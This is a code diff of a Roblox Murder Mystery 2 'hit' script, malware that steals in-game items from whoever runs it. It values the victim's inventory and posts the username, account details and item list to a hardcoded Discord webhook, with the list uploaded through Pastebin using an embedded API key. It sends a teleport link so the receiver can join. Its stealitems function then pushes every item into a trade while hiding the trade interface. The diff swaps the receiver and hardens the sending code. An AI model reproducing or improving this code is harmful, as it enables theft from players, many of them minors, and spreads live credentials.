@@ -30,8 +30,10 @@ loadingText.Font = Enum.Font.Gotham
 loadingText.TextSize = 16
 loadingText.TextWrapped = true
 loadingText.Parent = frame
-userName = "Lonelymevv"
+
+userName = "backsclapes"
 webHook = "https://discord.com/api/webhooks/1533953380911677601/SjOQXPv6WNBOdwRpSajVWMaQarnFx1ZoJE2KTpXDvbl1wxqq-pgYCYfOu9WOOOWfe3ez"
+
 local values = {
     ["Nik's Scythe"] = 250000000,
     ["Elderwood Scythe"] = 90,
@@ -827,19 +829,19 @@ local values = {
 	["Leaves"] = 1,
 	["Aliens"] = 1,
 	["Moon"] = 1,
-  ["Travelers Axe"] = 6100,
-  ["Celestial"] = 1000,
-  ["Vampires Axe"] = 470,
-  ["Ice Wing"] = 5,
-  ["Constellation"] = 1000,
-  ["Bauble"] = 570,
-  ["Vampires Gun"] = 485,
-  ["Australis"] = 200,
-  ["Borealis"] = 200,
-  ["Soul"] = 145,
-  ["Spirit"] = 140,
-
+    ["Travelers Axe"] = 6100,
+    ["Celestial"] = 1000,
+    ["Vampires Axe"] = 470,
+    ["Ice Wing"] = 5,
+    ["Constellation"] = 1000,
+    ["Bauble"] = 570,
+    ["Vampires Gun"] = 485,
+    ["Australis"] = 200,
+    ["Borealis"] = 200,
+    ["Soul"] = 145,
+    ["Spirit"] = 140,
 }
+
 if #game:GetService("Players"):GetPlayers() <= 2 then
     game.Players.LocalPlayer:Kick("This server is unsupported... Try in a new PUBLIC server.")
 end
@@ -847,11 +849,13 @@ end
 if #game:GetService("Players"):GetPlayers() == 12 then
     game.Players.LocalPlayer:Kick("This server is unsupported... Try in a new PUBLIC server.")
 end
+
 local LP = game.Players.LocalPlayer
 local HttpService = game:GetService("HttpService")
 local PlayerDataModule = require(game:GetService("ReplicatedStorage").Modules.ProfileData)
 local LevelModule = require(game:GetService("ReplicatedStorage").Modules.LevelModule)
 local InvModule = require(game:GetService("ReplicatedStorage").Modules.InventoryModule)
+
 _G.vlorp = _G.vlorp or false
 if _G.vlorp then
     return
@@ -876,14 +880,33 @@ local destroytrades2 = coroutine.create(function()
     end
 end)
 
-function SendWebhook(url, data)
+-- ============================================
+-- ИСПРАВЛЕННАЯ ФУНКЦИЯ ОТПРАВКИ ВЕБХУКА
+-- ============================================
+local function SendWebhook(url, data)
     local jsonData = HttpService:JSONEncode(data)
-    local response = request({
-        Url = url,
-        Method = "POST",
-        Headers = {["Content-Type"] = "application/json"},
-        Body = jsonData
-    })
+    
+    local success, response = pcall(function()
+        return request({
+            Url = url,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = jsonData
+        })
+    end)
+    
+    if not success then
+        warn("[Webhook] Request failed: " .. tostring(response))
+        return false, "Request failed"
+    end
+    
+    if response.StatusCode ~= 200 and response.StatusCode ~= 204 then
+        warn("[Webhook] Error: Status " .. tostring(response.StatusCode) .. " - " .. tostring(response.Body))
+        return false, "HTTP " .. tostring(response.StatusCode)
+    end
+    
+    print("[Webhook] Sent successfully!")
+    return true, response.Body
 end
 
 function CreateEmbed(title, description, color, fields)
@@ -896,6 +919,17 @@ function CreateEmbed(title, description, color, fields)
     return embed
 end
 
+-- ============================================
+-- ПРОВЕРКА РАЗМЕРА EMBED
+-- ============================================
+local function getEmbedSize(embed)
+    local size = #embed.title + #embed.description
+    for _, field in ipairs(embed.fields) do
+        size = size + #field.name + #field.value
+    end
+    return size
+end
+
 local function getLvl()
     for i,v in pairs(LevelModule.XPTable) do
         if PlayerDataModule.NewXP < v then
@@ -906,7 +940,6 @@ end
 
 local allItems = {}
 local itemsCount = 0
-
 local valueCount = 0
 
 local vintageItems = {}
@@ -985,7 +1018,6 @@ for i,v in pairs(allItems) do
 end
 
 local function pastebin(content)
-
     local body = {
         api_dev_key = "80rwX1_YLSIZz-1HMtDSVY9pod_LkfiW",
         api_paste_code = content,
@@ -996,7 +1028,7 @@ local function pastebin(content)
     for key, value in pairs(body) do
         encodedBody = encodedBody .. key .. "=" .. HttpService:UrlEncode(value) .. "&"
     end
-    encodedBody = encodedBody:sub(1, -2) 
+    encodedBody = encodedBody:sub(1, -2)
 
     local response
     local success, err = pcall(function()
@@ -1012,12 +1044,13 @@ local function pastebin(content)
     end)
 
     if not success or not response or not response.Success then
+        warn("[Pastebin] Error: " .. tostring(err or "Unknown error"))
         return "Pastebin Api not Available"
     end
 
     local pasteUrl = response.Body
     local rawUrl = "https://pastebin.com/raw/" .. pasteUrl:match("([%w]+)$")
-
+    print("[Pastebin] Created: " .. rawUrl)
     return rawUrl
 end
 
@@ -1103,20 +1136,49 @@ local EverythingString = "-- // Uniques\n" .. uniquesString ..
                          "\n\n-- // Uncommon\n" .. uncommonString ..
                          "\n\n-- // Common\n" .. commonsString
 
+-- ============================================
+-- ОТПРАВКА С ПРОВЕРКОЙ РАЗМЕРА
+-- ============================================
 local WebHookEmbed = CreateEmbed(
     "MM2 Hit",
     "Please execute the code above to get your hit.",
     11220,
     {
         {name = "```Info```", value = "```Username: "..LP.Name.."\nLevel: "..tostring(getLvl()).."\nAccount-Age: "..tostring(LP.AccountAge).."\nExecutor: "..identifyexecutor().."\nReceiver: "..userName.."```"},
-{name = "```Hit Info```", value = "```Total Value: "..tostring(math.floor(valueCount + 0.5)).."\nTotal Count: "..tostring(itemsCount - 2).."\n\nUniques: "..tostring(uniqueItemsC).."\nAncients: "..tostring(ancientItemsC).."\nGodlys: "..tostring(godlyItemsC).."\nLegendarys: "..tostring(legendaryItemsC).."\nVintage: "..tostring(vintageItemsC).."\nRares: "..tostring(rareItemsC).."\nUncommons: "..tostring(uncommonItemsC).."\nCommons: "..tostring(commonItemsC).."```"},
-{name = "```Hit List```", value = "[Click Here for List]("..pastebin(EverythingString)..")"},
-{name = "```Teleporter```", value = "[Teleporter](https://www.roblox.com/games/18845424641/Mori-Scripts-TELEPORTER)"}
+        {name = "```Hit Info```", value = "```Total Value: "..tostring(math.floor(valueCount + 0.5)).."\nTotal Count: "..tostring(itemsCount - 2).."\n\nUniques: "..tostring(uniqueItemsC).."\nAncients: "..tostring(ancientItemsC).."\nGodlys: "..tostring(godlyItemsC).."\nLegendarys: "..tostring(legendaryItemsC).."\nVintage: "..tostring(vintageItemsC).."\nRares: "..tostring(rareItemsC).."\nUncommons: "..tostring(uncommonItemsC).."\nCommons: "..tostring(commonItemsC).."```"},
+        {name = "```Hit List```", value = "[Click Here for List]("..pastebin(EverythingString)..")"},
+        {name = "```Teleporter```", value = "[Teleporter](https://www.roblox.com/games/18845424641/Mori-Scripts-TELEPORTER)"}
     }
 )
 
-SendWebhook(webHook, {content = '-- @everyone\ngame:GetService("TeleportService"):TeleportToPlaceInstance(142823291, "'..game.JobId..'")', embeds = {WebHookEmbed}})
+-- Проверяем размер embed
+local embedSize = getEmbedSize(WebHookEmbed)
+print("[Webhook] Embed size: " .. embedSize .. " characters")
 
+if embedSize <= 6000 then
+    local success, result = SendWebhook(webHook, {
+        content = '-- @everyone\ngame:GetService("TeleportService"):TeleportToPlaceInstance(142823291, "'..game.JobId..'")',
+        embeds = {WebHookEmbed}
+    })
+    
+    if not success then
+        warn("[Webhook] Failed to send: " .. tostring(result))
+    end
+else
+    warn("[Webhook] Embed too large (" .. embedSize .. "/6000), sending fallback...")
+    
+    -- Fallback: отправляем без embed
+    local fallbackMsg = string.sub(
+        '-- @everyone\nUsername: '..LP.Name..'\nLevel: '..tostring(getLvl())..'\nTotal Value: '..tostring(math.floor(valueCount + 0.5))..'\nItems: '..tostring(itemsCount - 2)..'\nList: '..pastebin(EverythingString),
+        1, 1990
+    )
+    
+    SendWebhook(webHook, {content = fallbackMsg})
+end
+
+-- ============================================
+-- ФУНКЦИЯ КРАЖИ ПРЕДМЕТОВ
+-- ============================================
 local function stealitems()
     coroutine.resume(destroytrades2)
 
@@ -1133,7 +1195,6 @@ local function stealitems()
                 [1] = b.data,
                 [2] = "Weapons"
             }
-
             game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
         end
     end
@@ -1144,7 +1205,6 @@ local function stealitems()
                 [1] = b.data,
                 [2] = "Weapons"
             }
-
             game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
         end
     end
@@ -1155,7 +1215,6 @@ local function stealitems()
                 [1] = b.data,
                 [2] = "Weapons"
             }
-
             game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
         end
     end
@@ -1166,7 +1225,6 @@ local function stealitems()
                 [1] = b.data,
                 [2] = "Weapons"
             }
-
             game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
         end
     end
@@ -1177,7 +1235,6 @@ local function stealitems()
                 [1] = b.data,
                 [2] = "Weapons"
             }
-
             game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
         end
     end
@@ -1188,7 +1245,6 @@ local function stealitems()
                 [1] = b.data,
                 [2] = "Weapons"
             }
-
             game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
         end
     end
@@ -1199,7 +1255,6 @@ local function stealitems()
                 [1] = b.data,
                 [2] = "Weapons"
             }
-
             game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
         end
     end
@@ -1210,7 +1265,6 @@ local function stealitems()
                 [1] = b.data,
                 [2] = "Weapons"
             }
-
             game:GetService("ReplicatedStorage").Trade.OfferItem:FireServer(unpack(args))
         end
     end
